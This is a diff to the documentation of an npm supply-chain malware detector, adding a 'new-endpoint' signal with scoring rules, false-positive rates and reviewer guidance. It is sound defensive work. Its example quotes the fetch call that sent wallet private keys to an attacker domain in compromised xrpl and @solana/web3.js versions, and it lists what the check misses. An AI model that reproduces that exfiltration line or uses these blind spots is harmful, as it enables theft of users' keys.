@@ -345,6 +345,14 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 
 The diff is per package, not per file: a behavior the package already had in some file does not score again when it shows up in another.
 
+### `new-endpoint`
+**40 points.** The new version started sending requests to a domain the previous one did not call. It counts an address written in the code itself and passed straight to a network call (`fetch`, `axios.post`, `https.request`, `got`, `new WebSocket`, `xhr.open`, `sendBeacon`), or in a constant at the top of the file. A new subdomain of a domain that was already called does not count (`api.x.com` and `cdn.x.com` are the same `x.com`), nor do `localhost`, the local network and `example.com`.
+
+- **Example:** `xrpl` 4.2.1 (2025) and `@solana/web3.js` 1.95.7 (2024), two wallet libraries that already used the network, gained a `fetch("https://0x9c.xyz/xc", { headers: { "ad-referral": seed } })` that sent the private key to a domain registered days before. It was the only change: without this signal both were LOW. With it, MEDIUM; counting the version's age (`recent-release`), HIGH.
+- **Legitimate when:** the library started talking to a new service of its own project (`prisma` 7 calls `prisma-generate-server.prisma.workers.dev`) or moved to another domain. In the legitimate packages measured, it happened in 1 of 451 major updates and in none of 2,122 updates within the major.
+- **What to do:** look at the domain in the reason and find the call in the diff. Be wary of a freshly registered domain unrelated to the project, and of what goes along in the request (key, seed, token, environment variables).
+- **Does not catch:** an address built at run time or stored far from the call, and a domain the previous version already called.
+
 ### `new-bin-behavior`
 **10 points.** The new version started using `child_process` or the network, but **only in the command-line executable** (`bin`) of a package that is also a library. It replaces the 30-point `new-child_process`/`new-network`.
 
